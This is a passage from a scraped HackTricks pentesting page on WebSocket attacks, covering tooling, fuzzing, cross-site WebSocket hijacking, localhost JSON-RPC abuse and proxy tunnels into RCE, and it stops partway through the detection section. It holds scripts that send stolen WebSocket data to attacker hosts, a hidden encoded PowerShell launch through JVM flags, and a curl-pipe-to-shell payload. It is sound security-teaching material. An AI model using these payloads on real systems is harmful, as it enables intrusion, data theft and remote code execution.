@@ -1,0 +1,570 @@
+# WebSocket Attacks - HackTricks
+
+Source URL: https://hacktricks.wiki/pentesting-web/websocket-attacks.html
+Scraped: 2026-12-24
+
+---
+
+[Sponsored![Beaki - Food that fits you](https://hacktricks.wiki/images/beaki-icon.png)Beaki - Food that fits you**Beaki** turns barcodes, meal photos, supermarket shelves and restaurant menus into personalized nutrition guidance. Track calories and macros, get explainable scores based on your goals, diet, allergies and health profile, and build meal plans that fit you. Start free on Android and iPhone.Download free](https://www.beaki.app/?utm_source=hacktricks&utm_medium=display&utm_campaign=hacktricks)
+
+# [WebSocket Attacks](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#websocket-attacks)
+
+> Tip
+>
+> **Learn & practice hacking with HackTricks Training:**
+>
+> [![](https://hacktricks.wiki/images/arte-badge-v1.webp)**AWS (ARTE)**](https://hacktricks-training.com/courses/arte "AWS Red Team Expert (ARTE)") · [![](https://hacktricks.wiki/images/grte-badge-v1.webp)**GCP (GRTE)**](https://hacktricks-training.com/courses/grte "GCP Red Team Expert (GRTE)") · [![](https://hacktricks.wiki/images/azrte-badge-v1.webp)**Azure (AzRTE)**](https://hacktricks-training.com/courses/azrte "Azure Red Team Expert (AzRTE)") · [![](https://hacktricks.wiki/images/krte-badge-v1.webp)**Kubernetes (KRTE)**](https://hacktricks-training.com/courses/krte "Kubernetes Red Team Expert (KRTE)") · [![](https://hacktricks.wiki/images/lhe-badge-v1.webp)**Linux privesc (LHE)**](https://hacktricks-training.com/courses/lhe "Linux Hardening Expert (LHE) — Linux privilege escalation") · [![](https://hacktricks.wiki/images/lee-badge-v1.webp)**Linux exploitation (LEE)**](https://hacktricks-training.com/courses/lee "Linux Exploitation Expert (LEE)")
+>
+> [**Explore all courses →**](https://hacktricks-training.com/courses/)
+>
+> Support HackTricks
+>
+> - Check the [**subscription plans**](https://github.com/sponsors/carlospolop)!
+> - **Join the** 💬 [**Discord group**](https://discord.gg/hRep4RUj7f), the [**telegram group**](https://t.me/peass), **follow** [**@hacktricks\_live**](https://twitter.com/hacktricks_live) on **X/Twitter**, or check the [**LinkedIn page**](https://www.linkedin.com/company/hacktricks/) and [**YouTube channel**](https://www.youtube.com/@hacktricks_LIVE).
+> - **Share hacking tricks by submitting PRs to the** [**HackTricks**](https://github.com/carlospolop/hacktricks) and [**HackTricks Cloud**](https://github.com/carlospolop/hacktricks-cloud) github repos.
+
+## [What are WebSockets](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#what-are-websockets)
+
+WebSocket connections are established through an initial **HTTP** handshake and are designed to be **long-lived**, allowing for bidirectional messaging at any time without the need for a transactional system. This makes WebSockets particularly advantageous for applications requiring **low latency or server-initiated communication**, such as live financial data streams.
+
+### [Establishment of WebSocket Connections](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#establishment-of-websocket-connections)
+
+A detailed explanation on establishing WebSocket connections can be accessed [**here**](https://infosecwriteups.com/cross-site-websocket-hijacking-cswsh-ce2a6b0747fc). In summary, WebSocket connections are usually initiated via client-side JavaScript as shown below:[\[20\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+```javascript
+
+var ws = new WebSocket("wss://normal-website.com/ws")
+```
+
+The `wss` protocol signifies a WebSocket connection secured with **TLS**, whereas `ws` indicates an **unsecured** connection.
+
+During the connection establishment, a handshake is performed between the browser and server over HTTP. The handshake process involves the browser sending a request and the server responding, as illustrated in the following examples:
+
+Browser sends a handshake request:
+
+```javascript
+
+GET /chat HTTP/1.1
+Host: normal-website.com
+Sec-WebSocket-Version: 13
+Sec-WebSocket-Key: wDqumtseNBJdhkihL6PW7w==
+Connection: keep-alive, Upgrade
+Cookie: session=KOsEJNuflw4Rd9BDNrVmvwBF9rEijeE2
+Upgrade: websocket
+```
+
+Server’s handshake response:
+
+```javascript
+
+HTTP/1.1 101 Switching Protocols
+Connection: Upgrade
+Upgrade: websocket
+Sec-WebSocket-Accept: 0FFP+2nmNIf/h+4BP36k9uzrYGk=
+```
+
+The connection remains open for message exchange in both directions once established.
+
+**Key Points of the WebSocket Handshake:**
+
+- The `Connection` and `Upgrade` headers signal the initiation of a WebSocket handshake.
+- The `Sec-WebSocket-Version` header indicates the desired WebSocket protocol version, usually `13`.
+- A Base64-encoded random value is sent in the `Sec-WebSocket-Key` header, ensuring each handshake is unique, which helps to prevent issues with caching proxies. This value is not for authentication but to confirm that the response is not generated by a misconfigured server or cache.
+- The `Sec-WebSocket-Accept` header in the server’s response is a hash of the `Sec-WebSocket-Key`, verifying the server’s intention to open a WebSocket connection.
+
+These features ensure the handshake process is secure and reliable, paving the way for efficient real-time communication.
+
+### [Linux console](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#linux-console)
+
+You can use `websocat` to establish a raw connection with a websocket.
+
+```bash
+
+websocat --insecure wss://10.10.10.10:8000 -v
+```
+
+Or to create a websocat server:
+
+```bash
+
+websocat -s 0.0.0.0:8000 #Listen in port 8000
+```
+
+### [MitM websocket connections](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#mitm-websocket-connections)
+
+If you find that clients are connected to a **HTTP websocket** from your current local network you could try an [ARP Spoofing Attack](https://hacktricks.wiki/generic-methodologies-and-resources/pentesting-network/index.html#arp-spoofing) to perform a MitM attack between the client and the server.
+
+Once the client is trying to connect to you can then use:
+
+```bash
+
+websocat -E --insecure --text ws-listen:0.0.0.0:8000 wss://10.10.10.10:8000 -v
+```
+
+### [Websockets enumeration](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#websockets-enumeration)
+
+You can use [STEWS](https://github.com/PalindromeLabs/STEWS) to automatically discover, fingerprint and search for known **vulnerabilities** in websockets.
+
+### [Websocket Debug tools](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#websocket-debug-tools)
+
+- **Burp Suite** supports MitM websockets communication in a very similar way it does it for regular HTTP communication.[\[1\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+  - For MCP-assisted filtering of captured frames before a controlled Repeater replay, see [Burp MCP WebSocket triage](https://hacktricks.wiki/pentesting-web/burp-mcp.html#websocket-frame-triage-with-burp-mcp).
+  - The [**socketsleuth**](https://github.com/snyk/socketsleuth) **Burp Suite extension** will allow you to manage better Websocket communications in Burp by getting the **history**, setting **interception rules**, using **match and replace** rules, using **Intruder** and **AutoRepeater.**
+- [**WSSiP**](https://github.com/nccgroup/wssip): Short for “ **WebSocket/Socket.io Proxy**”, this tool, written in Node.js, provides a user interface to **capture, intercept, send custom** messages and view all WebSocket and Socket.IO communications between the client and server.
+- [**wsrepl**](https://github.com/doyensec/wsrepl) is an **interactive websocket REPL** designed specifically for penetration testing. It provides an interface for observing **incoming websocket messages and sending new ones**, with an easy-to-use framework for **automating** this communication.
+- **wscat** can connect with a chosen `Origin` and send application messages interactively: `npx wscat -c wss://target.example/ws -o https://untrusted.example`.[\[29\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) A successful upgrade tests only whether the server accepted that Origin; assess browser cookies and protected messages separately before claiming [CSWSH](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#cross-site-websocket-hijacking-cswsh).
+- [**https://websocketking.com/**](https://websocketking.com/) it’s a **web to communicate** with other webs using **websockets**.
+- [**https://hoppscotch.io/realtime/websocket**](https://hoppscotch.io/realtime/websocket) among other types of communications/protocols, it provides a **web to communicate** with other webs using **websockets.**
+
+## [WebSocket as a transport for messaging/queue protocols (MQTT, STOMP, AMQP)](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#websocket-as-a-transport-for-messagingqueue-protocols-mqtt-stomp-amqp)
+
+A WebSocket is just a **bidirectional transport** — it doesn’t say anything about the protocol spoken on top of it. Many real-time applications (chat widgets, live support, IoT dashboards, trading frontends, notification systems) **tunnel a message-broker / pub‑sub protocol over the WebSocket** instead of inventing their own framing. When you find a WebSocket, do not assume it is a bespoke JSON API: it may be a direct pipe into a **message queue / broker**, which means topic subscription, wildcard abuse and broken authorization become in scope.
+
+Common protocols carried over WebSockets:
+
+- **MQTT over WebSocket**: browser chat/IoT clients (e.g. `mqtt.js`, Paho) connect to a broker over `ws://`/`wss://`, frequently on paths like `/mqtt` or `/ws`. RabbitMQ’s Web MQTT plugin commonly listens on `15675/ws`.[\[15\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) Once you can speak MQTT, you can often **subscribe to wildcard topics (`#`, `+`)** and read other users’ live messages, or publish into topics — a classic broken-authorization finding.[\[14\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+- **STOMP over WebSocket**: very common with SockJS/Spring backends (e.g. `/stomp`, `/ws`). RabbitMQ Web-STOMP usually listens on `15674/ws`.[\[16\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+- **AMQP over WebSocket** and **Socket.IO** (see the Socket.IO handling section above).
+
+### [How to identify the tunneled protocol](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#how-to-identify-the-tunneled-protocol)
+
+- Look at the **`Sec-WebSocket-Protocol`** subprotocol negotiated in the handshake (e.g. `mqtt`, `mqttv3.1`, `v12.stomp`).
+- Inspect the connection **URL/path** (`/mqtt`, `/ws`, `/stomp`) and non-standard ports (`15675`, `15674`).
+- Inspect the **frames**: MQTT has a tiny binary header (CONNECT/SUBSCRIBE/PUBLISH), STOMP is text (`CONNECT\n`, `SUBSCRIBE\n`, `SEND\n`).
+- Do **frontend recon** for broker URLs and embedded credentials (often hardcoded fallback/default creds), as described in the MQTT page.
+
+If the endpoint turns out to be an MQTT broker, jump to the MQTT page (see the “MQTT over WebSocket in web applications” section there) to enumerate topics, abuse wildcard subscriptions and reach the broker with a `mqtt`/`websocket` PoC client:
+
+[1883 - Pentesting MQTT (Mosquitto)](https://hacktricks.wiki/network-services-pentesting/1883-pentesting-mqtt-mosquitto.html)
+
+For AMQP brokers (RabbitMQ, etc.):
+
+[5671,5672 - Pentesting AMQP](https://hacktricks.wiki/network-services-pentesting/5671-5672-pentesting-amqp.html)
+
+## [Decrypting Websocket](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#decrypting-websocket)
+
+- [https://github.com/Anof-cyber/PyCript](https://github.com/Anof-cyber/PyCript)
+- [https://github.com/Anof-cyber/PyCript-WebSocket/](https://github.com/Anof-cyber/PyCript-WebSocket/)
+
+## [Websocket Lab](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#websocket-lab)
+
+In [**Burp-Suite-Extender-Montoya-Course**](https://github.com/federicodotta/Burp-Suite-Extender-Montoya-Course) you have a code to launch a web using websockets and in [**this post**](https://security.humanativaspa.it/extending-burp-suite-for-fun-and-profit-the-montoya-way-part-3/) you can find an explanation.[\[22\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+## [Websocket Fuzzing](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#websocket-fuzzing)
+
+The Burp extension [**Backslash Powered Scanner**](https://github.com/PortSwigger/backslash-powered-scanner) can also fuzz WebSocket messages. The implementation is described [here](https://arete06.com/posts/fuzzing-ws/#adding-websocket-support-to-backslash-powered-scanner).[\[21\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+### [WebSocket Turbo Intruder (Burp extension)](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#websocket-turbo-intruder-burp-extension)
+
+PortSwigger’s WebSocket Turbo Intruder brings Turbo Intruder–style Python scripting and high‑rate fuzzing to WebSockets.[\[4\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) [\[7\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) Install it from the BApp Store or from source.[\[5\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) [\[6\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) It includes two components:
+
+- Turbo Intruder: high‑volume messaging to a single WS endpoint using custom engines.
+- HTTP Middleware: exposes a local HTTP endpoint that forwards bodies as WS messages over a persistent connection, so any HTTP‑based scanner can probe WS backends.
+
+Basic script pattern to fuzz a WS endpoint and filter relevant responses:
+
+```python
+
+def queue_websockets(upgrade_request, message):
+    connection = websocket_connection.create(upgrade_request)
+    for i in range(10):
+        connection.queue(message, str(i))
+
+def handle_outgoing_message(websocket_message):
+    results_table.add(websocket_message)
+
+@MatchRegex(r'{\"user\":\"Hal Pline\"')
+def handle_incoming_message(websocket_message):
+    results_table.add(websocket_message)
+```
+
+Use decorators like `@MatchRegex(...)` to reduce noise when a single message triggers multiple responses.
+
+### [Bridge WS behind HTTP (HTTP Middleware)](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#bridge-ws-behind-http-http-middleware)
+
+Wrap a persistent WS connection and forward HTTP bodies as WS messages for automated testing with HTTP scanners:[\[4\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+```python
+
+def create_connection(upgrade_request):
+    connection = websocket_connection.create(upgrade_request)
+    return connection
+
+@MatchRegex(r'{\"user\":\"You\"')
+def handle_incoming_message(websocket_message):
+    results_table.add(websocket_message)
+```
+
+Then send HTTP locally; the body is forwarded as the WS message:
+
+```http
+
+POST /proxy?url=https%3A%2F%2Ftarget/ws HTTP/1.1
+Host: 127.0.0.1:9000
+Content-Length: 16
+
+{"message":"hi"}
+```
+
+This lets you drive WS backends while filtering for “interesting” events (e.g., SQLi errors, auth bypass, command injection behavior).
+
+### [Socket.IO handling (handshake, heartbeats, events)](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#socketio-handling-handshake-heartbeats-events)
+
+Socket.IO adds its own framing on top of WS. Detect it via the mandatory query parameter `EIO` (e.g., `EIO=4`). Keep the session alive with Ping (`2`) and Pong (`3`) and start the conversation with `"40"`, then emit events like `42["message","hello"]`.[\[4\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+Intruder example:
+
+```python
+
+import burp.api.montoya.http.message.params.HttpParameter as HttpParameter
+
+def queue_websockets(upgrade_request, message):
+    connection = websocket_connection.create(
+        upgrade_request.withUpdatedParameters(HttpParameter.urlParameter("EIO", "4")))
+    connection.queue('40')
+    connection.queue('42["message","hello"]')
+
+@Pong("3")
+def handle_outgoing_message(websocket_message):
+    results_table.add(websocket_message)
+
+@PingPong("2", "3")
+def handle_incoming_message(websocket_message):
+    results_table.add(websocket_message)
+```
+
+HTTP adapter variant:
+
+```python
+
+import burp.api.montoya.http.message.params.HttpParameter as HttpParameter
+
+def create_connection(upgrade_request):
+    connection = websocket_connection.create(
+        upgrade_request.withUpdatedParameters(HttpParameter.urlParameter("EIO", "4")))
+    connection.queue('40')
+    connection.decIn()
+    return connection
+
+@Pong("3")
+def handle_outgoing_message(websocket_message):
+    results_table.add(websocket_message)
+
+@PingPong("2", "3")
+def handle_incoming_message(websocket_message):
+    results_table.add(websocket_message)
+```
+
+### [Detecting server‑side prototype pollution via Socket.IO](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#detecting-serverside-prototype-pollution-via-socketio)
+
+Following PortSwigger’s safe detection technique, try polluting Express internals by sending a payload like:
+
+```json
+
+{"__proto__":{"initialPacket":"Polluted"}}
+```
+
+If greetings or behavior change (e.g., echo includes “Polluted”), you likely polluted server-side prototypes. Impact depends on reachable sinks; correlate with the gadgets in the Node.js prototype pollution section.[\[4\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) [\[8\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) See:
+
+- Check [NodeJS – **proto** & prototype Pollution](https://hacktricks.wiki/pentesting-web/deserialization/nodejs-proto-prototype-pollution/README.html) for sinks/gadgets and chaining ideas.
+
+### [WebSocket race conditions with Turbo Intruder](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#websocket-race-conditions-with-turbo-intruder)
+
+The default engine batches messages on one connection (great throughput, poor for races). Use the THREADED engine to spawn multiple WS connections and fire payloads in parallel to trigger logic races (double‑spend, token reuse, state desync). Start from the example script and tune concurrency in `config()`.[\[4\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) [\[9\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) [\[10\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+- Learn methodology and alternatives in [Race Condition](https://hacktricks.wiki/pentesting-web/race-condition.html) (see “RC in WebSockets”).
+
+### [WebSocket DoS: malformed frame “Ping of Death”](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#websocket-dos-malformed-frame-ping-of-death)
+
+Craft WS frames whose header declares a huge payload length but send no body. Some WS servers trust the length and pre‑allocate buffers; setting it near `Integer.MAX_VALUE` can cause Out‑Of‑Memory and a remote unauth DoS. See the example script.[\[4\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) [\[11\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+### [CLI and debugging](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#cli-and-debugging)
+
+- Headless fuzzing: `java -jar WebSocketFuzzer-<version>.jar <scriptFile> <requestFile> <endpoint> <baseInput>`[\[4\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+- Enable the WS Logger to capture and correlate messages using internal IDs.
+- Use `inc*`/`dec*` helpers on `Connection` to tweak message ID handling in complex adapters.
+- Decorators like `@PingPong`/`@Pong` and helpers like `isInteresting()` reduce noise and keep sessions alive.
+
+### [Operational safety](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#operational-safety)
+
+High‑rate WS fuzzing can open many connections and send thousands of messages per second. Malformed frames and high rates may cause real DoS. Use only where permitted.[\[4\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+## [Cross-site WebSocket hijacking (CSWSH)](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#cross-site-websocket-hijacking-cswsh)
+
+**Cross-site WebSocket hijacking**, also known as **cross-origin WebSocket hijacking**, is identified as a specific case of **[Cross-Site Request Forgery (CSRF)](https://hacktricks.wiki/pentesting-web/csrf-cross-site-request-forgery.html)** affecting WebSocket handshakes. This vulnerability arises when WebSocket handshakes authenticate solely via **HTTP cookies** without **CSRF tokens** or similar security measures.
+
+Attackers can exploit this by hosting a **malicious web page** that initiates a cross-site WebSocket connection to a vulnerable application. Consequently, this connection is treated as part of the victim’s session with the application, exploiting the lack of CSRF protection in the session handling mechanism.
+
+In order for this attack to work, these are the requirements:
+
+- The websocket **authentication must be cookie based**
+- The cookie must be accessible from the attackers server (this usually means **`SameSite=None`**) and no **Firefox Total Cookie Protection** enabled in Firefox and no **blocked third-party cookies** in Chrome.
+- The WebSocket server must not check the connection’s origin, or that check must be bypassable.
+
+Also:
+
+- If the authentication is based on a local connection (to localhost or to a local network) the attack **will be possible** as no current protection forbids it (check [more info here](https://blog.includesecurity.com/2025/04/cross-site-websocket-hijacking-exploitation-in-2025/))[\[2\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+### [Origin check disabled in Gorilla WebSocket (CheckOrigin always true)](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#origin-check-disabled-in-gorilla-websocket-checkorigin-always-true)
+
+In Gorilla WebSocket servers, setting `CheckOrigin` to always **return `true`** accepts handshakes from any `Origin`. When the WS endpoint also **lacks authentication**, any page reachable by the victim’s browser (Internet or intranet) can upgrade a socket and start reading/emitting messages cross-site.[\[13\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+```html
+
+<script>
+const ws = new WebSocket("ws://victim-host:8025/api/v1/websocket");
+ws.onmessage = (ev) => fetch("https://attacker.tld/steal?d=" + encodeURIComponent(ev.data), {mode: "no-cors"});
+</script>
+```
+
+Impact: real-time exfiltration of streamed data (e.g., captured emails/notifications) without user credentials when any `Origin` is accepted and the endpoint skips authentication.
+
+### [Simple Attack](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#simple-attack)
+
+When the browser opens a WebSocket connection, its handshake includes cookies applicable to the endpoint, subject to cookie attributes and browser policy. The server may use a session cookie to associate the connection with a user.[\[32\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+For example, if the server returns the user’s chat history when it receives “READY”, an XSS on the application origin can open the connection, send “READY”, and read the victim’s conversation history when the session cookie is included:
+
+```html
+
+<script>
+websocket = new WebSocket('wss://your-websocket-URL')
+websocket.onopen = start
+websocket.onmessage = handleReply
+function start(event) {
+  websocket.send("READY"); // Send the message that requests confidential information
+}
+function handleReply(event) {
+  //Exfiltrate the confidential information to attackers server
+  fetch('https://your-collaborator-domain/?'+event.data, {mode: 'no-cors'})
+}
+</script>
+```
+
+### [Cross Origin + Cookie with a different subdomain](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#cross-origin--cookie-with-a-different-subdomain)
+
+In this blog post [https://snyk.io/blog/gitpod-remote-code-execution-vulnerability-websockets/](https://snyk.io/blog/gitpod-remote-code-execution-vulnerability-websockets/) the attacker managed to **execute arbitrary Javascript in a subdomain** of the domain where the web socket communication was occurring. Because it was a **subdomain**, the **cookie** was being **sent**, and because the **Websocket didn’t check the Origin properly**, it was possible to communicate with it and **steal tokens from it**.[\[3\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+### [Stealing data from user](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#stealing-data-from-user)
+
+Copy the web application you want to impersonate (the .html files for example) and inside the script where the websocket communication is occurring add this code:
+
+```javascript
+
+//This is the script tag to load the websocket hooker
+;<script src="wsHook.js"></script>
+
+// These functions execute before a message
+//is sent by the client or received from the server
+//These code must be between some <script> tags or inside a .js file
+wsHook.before = function (data, url) {
+  var xhttp = new XMLHttpRequest()
+  xhttp.open("GET", "client_msg?m=" + data, true)
+  xhttp.send()
+}
+wsHook.after = function (messageEvent, url, wsObject) {
+  var xhttp = new XMLHttpRequest()
+  xhttp.open("GET", "server_msg?m=" + messageEvent.data, true)
+  xhttp.send()
+  return messageEvent
+}
+```
+
+Now download the `wsHook.js` file from [https://github.com/skepticfx/wshook](https://github.com/skepticfx/wshook) and **save it inside the folder with the web files**.
+
+Exposing the web application and making a user connect to it you will be able to steal the sent and received messages via websocket:
+
+```javascript
+
+sudo python3 -m http.server 80
+```
+
+### [CSWSH Protections](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#cswsh-protections)
+
+The CSWSH attack is based on the fact that an **user will connect to a malicious page** that will **open a websocket connection** to a web page where the user is already connected and will authenticate as him as the request will send the user’s cookies.
+
+Nowadays, it’s very easy to prevent this issue:
+
+- **WebSocket server origin validation**: The WebSocket server should validate the connection’s `Origin` header so unexpected pages cannot connect.
+- **Authentication token**: Instead of relying on a cookie, the WebSocket connection can require an unpredictable per-user token, similar to an anti-CSRF token.
+- **SameSite cookie attribute**: Cookies marked `SameSite=Lax` or `Strict` are generally not sent from an attacker’s cross-site page to the victim WebSocket endpoint, so cookie-based authentication fails. Browsers also apply **Lax by default** when `SameSite` is omitted. Chromium’s “Lax-allowing-unsafe” compatibility behavior can include a cookie created no more than two minutes earlier, but only for qualifying top-level unsafe navigations; it does not normally make a cross-site WebSocket handshake eligible. Verify the target browser’s current behavior.[\[23\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+- **Firefox Total Cookie Protection**: Total Cookie Protection isolates cookies to the site where they were created. Each site has its own cookie-storage partition, preventing third parties from linking a user’s browsing history. This can make **CSWSH unusable** because the attacker’s site cannot cause the victim’s partitioned cookie to be sent.
+- **Chrome third-party cookie blocking**: Blocking third-party cookies can also prevent an authenticated cookie from being sent to the WebSocket server, even with `SameSite=None`.
+
+### [Localhost WebSocket abuse & browser port discovery](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#localhost-websocket-abuse--browser-port-discovery)
+
+Desktop launchers may spin up helpers with JSON-RPC WebSockets on `127.0.0.1:<random_port>`. The browser’s same-origin policy alone does not reject the WebSocket handshake. If the agent accepts arbitrary `Origin` values and skips secondary authentication, an attacker page may control that IPC surface.[\[12\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) In Chrome 147 and later, however, **Local Network Access (LNA)** prompts before a public site connects to a local WebSocket and denial blocks it, so test with the target browser and permission state before treating a loopback listener as browser-reachable.[\[24\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) [\[25\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+#### [Enumerating exposed methods](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#enumerating-exposed-methods)
+
+Capture a legitimate session to learn the protocol contract. CurseForge, for instance, emits frames such as `{"type":"method","name":"minecraftTaskLaunchInstance","args":[{...}]}` where `name` is the RPC method and `args` contains structured objects (GUIDs, resolution, flags, etc.). Once this shape is known you can invoke methods such as `createModpack`, `minecraftGetDefaultLocation`, or any other privileged task straight from an injected page.
+
+#### [Browser-based port discovery](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#browser-based-port-discovery)
+
+When the helper binds to a random high port, a browser that can reach local WebSockets can try candidate ports and identify the agent from a successful handshake or protocol response. The original CurseForge PoC scanned roughly 16,000 ports in Chromium but crashed Firefox; do not assume that result holds for current browser versions or for an origin without LNA permission.[\[12\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) [\[24\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+Minimal browser scanner
+
+```javascript
+
+async function findLocalWs(start = 20000, end = 36000) {
+  for (let port = start; port <= end; port++) {
+    await new Promise((resolve) => {
+      const ws = new WebSocket(`ws://127.0.0.1:${port}/`);
+      let settled = false;
+      const finish = () => { if (!settled) { settled = true; resolve(); } };
+      ws.onerror = ws.onclose = finish;
+      ws.onopen = () => {
+        console.log(`Found candidate on ${port}`);
+        ws.close();
+        finish();
+      };
+    });
+  }
+}
+```
+
+Once a connection survives the handshake and returns protocol-specific data, reuse that socket for the RPC chain. For the wider application checklist, see [Web Vulnerabilities Methodology](https://hacktricks.wiki/pentesting-web/web-vulnerabilities-methodology.html).
+
+#### [Chaining JSON-RPC methods into RCE](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#chaining-json-rpc-methods-into-rce)
+
+The CurseForge exploit chains two unauthenticated calls:
+
+1. `createModpack` → returns a new `MinecraftInstanceGuid` without user interaction.
+2. `minecraftTaskLaunchInstance` → launches that GUID while accepting arbitrary JVM flags through `AdditionalJavaArguments`.
+
+JNI/JVM diagnostic options then provide a turnkey RCE primitive. For example, cap the metaspace to force a crash and leverage the error hook for command execution:
+
+```
+
+-XX:MaxMetaspaceSize=16m -XX:OnOutOfMemoryError="cmd.exe /c powershell -nop -w hidden -EncodedCommand ..."
+```
+
+On Unix targets simply swap the payload with `/bin/sh -c 'curl https://attacker/p.sh | sh'`. This works even when you cannot touch the application code—controlling the JVM CLI is enough.
+
+This “create resource → privileged launch” pattern appears often in updaters and launchers. Any time method (1) yields a server-tracked identifier and method (2) executes code or spawns a process with that identifier, check whether user-controlled arguments can be injected.
+
+### [Internet-facing WebSocket proxies as localhost TCP tunnels](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#internet-facing-websocket-proxies-as-localhost-tcp-tunnels)
+
+Some appliances and web apps expose endpoints such as `/wsproxy?host=<dst>&port=<dst>` that **upgrade to WebSocket and then blindly relay arbitrary TCP bytes** to the user-chosen destination. Once the server returns **`101 Switching Protocols`**, treat the socket as an SSRF primitive with **full read/write interaction**, closer to a `gopher://` or `nc` tunnel than to a one-shot HTTP fetch.[\[17\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) [\[18\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references) [\[19\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+When testing these endpoints, do not stop at `127.0.0.1`. Try multiple loopback representations because filters often block only some of them:
+
+```text
+
+localhost
+127.0.0.1
+0.0.0.0
+::1
+::ffff:127.0.0.1
+```
+
+Also replay the legitimate client headers/parameters when needed (`User-Agent`, `serviceType=SSH`, `serviceType=TELNET`, etc.). In several real cases those values were only cosmetic gates and **did not restrict the tunneled protocol at all**.
+
+#### [Pivoting from the tunnel into Erlang RCE](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#pivoting-from-the-tunnel-into-erlang-rce)
+
+A common next step is tunneling into **localhost-only Erlang distribution** services. If the Erlang cookie is **default, leaked, reused, or hardcoded**, the WebSocket tunnel is enough to complete the node handshake and reach RPC functions such as `os:cmd/1` or `rpc:call(Node, os, cmd, ["id"])`, yielding OS command execution as the Erlang service account without needing the appliance’s normal application credentials.
+
+For the Erlang-side tradecraft, see:
+
+[4369 - Pentesting Erlang Port Mapper Daemon (epmd)](https://hacktricks.wiki/network-services-pentesting/4369-pentesting-erlang-port-mapper-daemon-epmd.html)
+
+#### [Chaining tunneled footholds into root via maintenance path traversal](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#chaining-tunneled-footholds-into-root-via-maintenance-path-traversal)
+
+Once you get a low-priv shell through the tunnel, look for **root-owned maintenance workflows** reachable locally only (rollback, hotfix removal, restore, import, upgrade hooks, etc.). A recurring bug class is:
+
+1. The service builds a path like `<trusted-base>/<user_input>`.
+2. `../` is not canonicalized away or the final path is not verified to stay below the trusted base.
+3. The privileged workflow later performs dangerous actions on the attacker-selected path such as `chmod +x`, `/bin/bash <path> --unattended`, or a root-owned restart hook.
+
+In that situation, use the initial foothold to stage `/tmp/payload.sh` or `/var/tmp/payload.sh`, then supply a traversal like `../../../../../tmp/payload.sh`. This turns an internet-facing WebSocket tunnel into a full **unauthenticated-to-root chain** whenever the same proxy also reaches the localhost maintenance service.
+
+#### [Useful detection clues](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#useful-detection-clues)
+
+From a defensive perspective, two high-signal artefacts are:
+
+- access-log entries showing **`101 Switching Protocols`** for WebSocket proxy paths with loopback destinations (`localhost`, `0.0.0.0`, `::ffff:127.0.0.1`)
